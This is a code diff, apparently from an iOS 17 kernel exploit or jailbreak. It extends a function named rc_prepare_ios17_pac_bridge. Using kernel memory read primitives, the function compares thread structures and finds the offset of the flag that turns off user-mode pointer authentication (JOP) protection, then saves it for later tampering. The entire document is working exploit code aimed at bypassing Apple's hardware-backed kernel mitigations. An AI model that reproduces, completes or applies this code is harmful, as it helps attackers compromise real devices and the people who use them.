@@ -761,6 +761,15 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         return false;
     }
 
+    uint64_t targetThreadAddr2 = 0;
+    if (off_thread_task_threads_next != 0) {
+        uint64_t candNext = kread64(targetThreadAddr + off_thread_task_threads_next);
+        if (is_kaddr_valid(candNext) && candNext != targetThreadAddr &&
+            thread_get_task(candNext) == g_RC_taskAddr) {
+            targetThreadAddr2 = candNext;
+        }
+    }
+
     char diagSummary[360];
     size_t dPos = 0;
     diagSummary[0] = '\0';
@@ -768,6 +777,8 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
     uint32_t singleOff[8] = {0};
     uint32_t singleMask[8] = {0};
     int nSingle = 0;
+    uint32_t bit0Off = 0;
+    int nBit0 = 0;
     int oracleTries = 0;
 
     for (uint32_t off = 0x40U; off < 0x450U; off += 4U) {
@@ -776,11 +787,13 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         uint64_t sq2 = kread64(selfThreadAddr2 + (off & ~7ULL));
         uint64_t tq  = kread64(targetThreadAddr + (off & ~7ULL));
         if (is_kaddr_valid(sq1) || is_kaddr_valid(sq2) || is_kaddr_valid(tq)) continue;
+        if (targetThreadAddr2 && is_kaddr_valid(kread64(targetThreadAddr2 + (off & ~7ULL)))) continue;
 
         uint32_t sw1 = kread32(selfThreadAddr + off);
         uint32_t sw2 = kread32(selfThreadAddr2 + off);
         uint32_t tw  = kread32(targetThreadAddr + off);
         if (sw1 != sw2 || sw1 == tw) continue;
+        if (targetThreadAddr2 && kread32(targetThreadAddr2 + off) != tw) continue;
 
         uint32_t clearMask = sw1 & ~tw;
         bool smallFlags = (sw1 < 0x10000U && tw < 0x10000U);
@@ -798,12 +811,24 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
             singleOff[nSingle] = off;
             singleMask[nSingle] = clearMask;
             nSingle++;
+            if (clearMask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT) {
+                bit0Off = off;
+                nBit0++;
+            }
         }
         if (dPos + 32 < sizeof(diagSummary)) {
             int n = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos,
                              "%s0x%x:%x/%x", dPos ? " " : "", off, sw1, tw);
             if (n > 0) dPos += (size_t)n;
         }
+    }
+
+    if (nBit0 == 1) {
+        off_thread_machine_flags = bit0Off;
+        g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+        RC_DIAG("iOS17 arm64 machine_flags bit0 off=0x%x bit=0x%x [%s]",
+                off_thread_machine_flags, g_RC_disableJopMask, diagSummary);
+        return true;
     }
 
     if (nSingle == 1) {
